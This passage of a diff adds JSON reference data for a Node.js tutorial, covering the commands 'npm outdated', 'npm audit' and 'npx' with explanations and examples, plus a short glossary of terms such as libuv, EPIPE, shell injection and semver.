+     "out": "",
+     "anat": null,
+     "line": 1530
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 1520
+  },
+  {
+   "t": "cmd",
+   "name": "npm outdated",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "List dependencies that have newer versions: what your range allows (Wanted) and the newest (Latest).",
+   "syntax": "npm outdated [--long]      npm update [pkg]",
+   "how": [
+    {
+     "t": "p",
+     "text": "Compares installed versions with the registry. `npm update` moves packages to Wanted, staying inside your ranges, and updates the lockfile. Reaching Latest across a major version is a deliberate `npm install pkg@major`, after reading the changelog. The command exits 1 when anything is outdated.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "dependencies",
+    "updates"
+   ],
+   "see": [
+    "npm audit",
+    "npm install"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Check, then update within ranges",
+     "code": "npm outdated\nnpm update",
+     "out": "",
+     "anat": null,
+     "line": 1543
+    },
+    {
+     "kind": "pipe",
+     "desc": "Fail a script when something is outdated",
+     "code": "npm outdated > /dev/null || echo \"dependencies need attention\"",
+     "out": "",
+     "anat": null,
+     "line": 1546
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 1535
+  },
+  {
+   "t": "cmd",
+   "name": "npm audit",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "Check the installed dependency tree against known security advisories, and optionally fix them.",
+   "syntax": "npm audit [--omit=dev] [--json]      npm audit fix",
+   "how": [
+    {
+     "t": "p",
+     "text": "Sends the lockfile's package list to the registry, which answers with matching advisories (severity, affected range, fixed version). `npm audit fix` applies upgrades that stay within your ranges; `--force` also crosses major versions and can break your code. Not every advisory matters for your use (a denial-of-service bug in a parser you never feed untrusted data), but read each high one.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "security",
+    "dependencies"
+   ],
+   "see": [
+    "npm outdated"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Audit and fix what is compatible",
+     "code": "npm audit\nnpm audit fix",
+     "out": "",
+     "anat": null,
+     "line": 1559
+    },
+    {
+     "kind": "pipe",
+     "desc": "Count advisories by severity with jq",
+     "code": "npm audit --json | jq '.metadata.vulnerabilities'",
+     "out": "",
+     "anat": null,
+     "line": 1562
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 1551
+  },
+  {
+   "t": "cmd",
+   "name": "npx",
+   "cat": "web-npm",
+   "os": "node",
+   "sum": "Run a command from a package: the project's local copy if installed, otherwise a temporary download.",
+   "syntax": "npx [-y] pkg[@version] [args...]",
+   "how": [
+    {
+     "t": "p",
+     "text": "Looks for the command in `node_modules/.bin`, then in a cache, and otherwise offers to download the package (`-y` skips the question) and runs it. The same supply-chain caution applies: a typo in the name downloads and runs someone else's code.",
+     "line": 1
+    }
+   ],
+   "tags": [
+    "tools",
+    "run"
+   ],
+   "see": [
+    "npm install",
+    "npm run"
+   ],
+   "flags": [],
+   "examples": [
+    {
+     "kind": "ex",
+     "desc": "Check a semver range without installing anything into the project",
+     "code": "npx -y semver -r '^5.1.0' 5.0.2 5.1.0 5.3.0 6.0.0",
+     "out": "",
+     "anat": null,
+     "line": 1592
+    },
+    {
+     "kind": "pipe",
+     "desc": "Format check in CI: exit status says whether files are formatted",
+     "code": "npx prettier --check app.js server.js || echo \"run: npx prettier --write .\"",
+     "out": "",
+     "anat": null,
+     "line": 1594
+    }
+   ],
+   "gotchas": [],
+   "notes": [],
+   "line": 1584
+  },
+  {
+   "t": "h",
+   "level": 2,
+   "text": "Key terms and what comes next",
+   "id": "glossary-and-next-steps",
+   "line": 2655
+  },
+  {
+   "t": "p",
+   "text": "Next: [Building Servers with Node](#node-servers) keeps this folder and Express and turns them into a server: routes, configuration, CORS, debugging and tests."
+  }
+ ],
+ "terms": [
+  {
+   "term": "Node.js",
+   "def": "A JavaScript runtime built on V8 and libuv that runs JavaScript outside the browser with access to files, processes and the network",
+   "line": 2657
+  },
+  {
+   "term": "libuv",
+   "def": "The C library that gives Node its event loop, asynchronous I/O and thread pool",
+   "line": 2658
+  },
+  {
+   "term": "EventEmitter",
+   "def": "A Node object that calls registered listener functions synchronously when it emits a named event",
+   "line": 2662
+  },
+  {
+   "term": "stream (Node.js)",
+   "def": "An object that moves data in chunks (Readable, Writable, Transform) with back-pressure, so memory stays bounded",
+   "line": 2663
+  },
+  {
+   "term": "EPIPE",
+   "def": "\"Broken pipe\": the error from writing to a pipe whose reader has closed it",
+   "line": 2664
+  },
+  {
+   "term": "shell injection",
+   "def": "Running attacker-controlled text as shell code because data was pasted into a command string",
+   "line": 2665
+  },
+  {
+   "term": "package-lock.json",
+   "def": "The file recording the exact version and integrity hash of every installed package",
+   "line": 2667
+  },
+  {
+   "term": "semver",
+   "def": "Semantic versioning: MAJOR.MINOR.PATCH, where only a major change may break compatibility",
+   "line": 2668
+  }
+ ]
+}
